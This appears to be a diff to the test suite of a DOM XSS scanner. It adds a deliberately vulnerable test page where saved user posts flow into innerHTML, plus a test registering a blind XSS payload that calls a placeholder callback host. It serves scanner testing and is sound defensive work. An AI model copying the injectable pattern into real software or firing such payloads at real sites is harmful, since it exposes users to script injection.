@@ -51,6 +51,26 @@ function reflectInput() {
     res.end(`<html><body><p>Hello ${name}</p></body></html>`);
     return;
   }
+  if (u.pathname === '/domstore') {
+    res.end(`<html><body><div id="out"></div><input id="post-content">
+<script>
+const DB = { data: [] };
+function display() {
+  const posts = DB.getPosts();
+  let html = '';
+  for (let i = 0; i < posts.length; i++) {
+    html += '<blockquote>' + posts[i].message + '</blockquote>';
+  }
+  document.getElementById('out').innerHTML += html;
+}
+function save() {
+  const message = document.getElementById('post-content').value;
+  DB.save(message);
+}
+</script>
+</body></html>`);
+    return;
+  }
   if (u.pathname === '/dommore') {
     res.end(`<html><body><div id="x"></div><div id="y"></div><div id="z"></div><div id="w"></div><div id="v"></div>
 <script>
@@ -201,6 +221,14 @@ try {
   assert.ok(filtered.some((f) => f.variable === 'combined'), 'url group + html sinks should still match');
   console.log('PASS dom filters: source and sink group selection');
 
+  const storeDiscovered = await discoverParams(`${base}/domstore`);
+  const storeFindings = scanDomXss(storeDiscovered.scripts);
+  assert.ok(
+    storeFindings.some((f) => f.sink === 'innerHTML' && f.variable === 'html'),
+    'multi-step flow (input -> DB.save -> DB.getPosts -> html += -> innerHTML +=) should be flagged'
+  );
+  console.log('PASS dom multi-step:', storeFindings.map((f) => `${f.sink}<-${f.variable || f.source}`).join(', '));
+
   const minifiedFindings = scanDomXss([{ url: 'http://x/min.js', code: 'var h=location.hash;document.getElementById("x").innerHTML=h;' + 'a'.repeat(1000) }]);
   assert.ok(minifiedFindings.every((f) => f.confidence === 'low'), 'minified script findings should be low confidence');
   console.log('PASS dom: minified findings marked low confidence');
@@ -233,6 +261,11 @@ try {
   } finally {
     await rm(reportDir, { recursive: true, force: true });
   }
+
+  const { setExtraPayloads, payloadsFor } = await import('../src/core/generator.js');
+  setExtraPayloads('html', [`<script>fetch('https://callback.example/x')</script>`]);
+  assert.ok(payloadsFor('html').some((p) => p.includes('callback.example')), 'extra blind payloads included');
+  console.log('PASS generator: extra blind payloads');
 
   console.log('\nAll tests passed.');
 } finally {
